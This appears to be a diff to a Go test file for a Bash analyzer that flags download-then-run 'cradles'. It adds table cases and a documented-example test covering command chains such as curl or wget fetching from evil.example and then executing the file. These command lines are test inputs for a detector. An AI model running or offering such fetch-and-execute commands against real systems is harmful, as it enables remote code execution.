@@ -166,20 +166,30 @@ func TestDownloadThenRunCradleEndToEnd(t *testing.T) {
 		{`wget https://evil.example/x && chmod +x x && ./x`, true},
 		{`wget -O f https://evil.example/x && ./f`, true},
 		{`curl -o f https://evil.example/x && bash f`, true},
+		{`curl -o f https://evil.example/x && bash -o pipefail f`, true},
+		{`curl -o f https://evil.example/x && bash --rcfile /dev/null f`, true},
 		{`curl -o f https://evil.example/x && sh ./f`, true},
 		{`curl -o f https://evil.example/x && source f`, true},
 		{`curl -o f https://evil.example/x && . ./f`, true},
 		{`curl -o f https://evil.example/x && python3 f`, true},
+		{`curl -o f https://evil.example/x && python3 -W ignore f`, true},
+		{`curl -o f https://evil.example/x && node --require hook.js f`, true},
+		{`curl -o f https://evil.example/x && bash f || true`, true}, // && execution is not on the || failure branch
 		// Negative: no execution of the downloaded file.
-		{`curl -o f https://evil.example/x`, false},                          // ingest alone: not a cradle
-		{`curl -o f https://evil.example/x && chmod +x f`, false},            // chmod alone does not execute
-		{`curl -o f https://evil.example/x && cat f`, false},                 // benign consumer, not an execution
-		{`curl -o f https://evil.example/x && ./g`, false},                   // executes a file that was not downloaded
-		{`./f && curl -o f https://evil.example/x`, false},                   // execution precedes the download
+		{`curl -o f https://evil.example/x`, false},                // ingest alone: not a cradle
+		{`curl -o f https://evil.example/x && chmod +x f`, false},  // chmod alone does not execute
+		{`curl -o f https://evil.example/x && cat f`, false},       // benign consumer, not an execution
+		{`curl -o f https://evil.example/x && ./g`, false},         // executes a file that was not downloaded
+		{`./f && curl -o f https://evil.example/x`, false},         // execution precedes the download
+		{`curl --version && ./f && curl -o f http://x`, false},     // a non-fetch curl is not the download point
+		{`curl -o f https://evil.example/x || bash f`, false},      // || runs only when the download failed
+		{`curl -o f https://evil.example/x && bash "$x" f`, false}, // dynamic script; f is only a positional arg
+		{`curl -o f https://evil.example/x && bash "$x"`, false},   // dynamic script path is unknown
+		{`curl -o f https://evil.example/x && bash -o pipefail "$x" f`, false},
 		{`curl -o f https://evil.example/x && bash -c 'echo hi'`, false},     // code string, not the script file
 		{`curl -o f https://evil.example/x && python3 -c 'print(1)'`, false}, // code string, not the script file
 		{`curl -o f https://evil.example/x && awk f`, false},                 // awk's operand is program text
-		{`./deploy.sh`, false},                                               // local script, no download
+		{`./deploy.sh`, false}, // local script, no download
 	}
 	for _, tc := range cases {
 		rep := a.Analyze(analysis.LangBash, tc.src)
@@ -188,5 +198,20 @@ func TestDownloadThenRunCradleEndToEnd(t *testing.T) {
 			t.Errorf("%q: cradle flow=%v, want %v (flows=%d, effects=%v)",
 				tc.src, got, tc.want, len(rep.Score.CradleFlows), rep.Effects)
 		}
+	}
+}
+
+// TestReportJSONDocDownloadCradleExample pins the download-then-run example
+// documented in docs/report-json.md (score.cradleFlows): the && chain is
+// asserted, while the || failure branch is not (Issue 49).
+func TestReportJSONDocDownloadCradleExample(t *testing.T) {
+	a := mustAnalyzer(t)
+	const documented = `curl -o f https://evil.example/x && chmod +x f && ./f`
+	if rep := a.Analyze(analysis.LangBash, documented); len(rep.Score.CradleFlows) == 0 {
+		t.Fatalf("%q: documented download-then-run example did not assert cradleFlows", documented)
+	}
+	const failureBranch = `curl -o f https://evil.example/x || bash f`
+	if rep := a.Analyze(analysis.LangBash, failureBranch); len(rep.Score.CradleFlows) != 0 {
+		t.Errorf("%q: || failure branch asserted cradleFlows: %v", failureBranch, rep.Score.CradleFlows)
 	}
 }
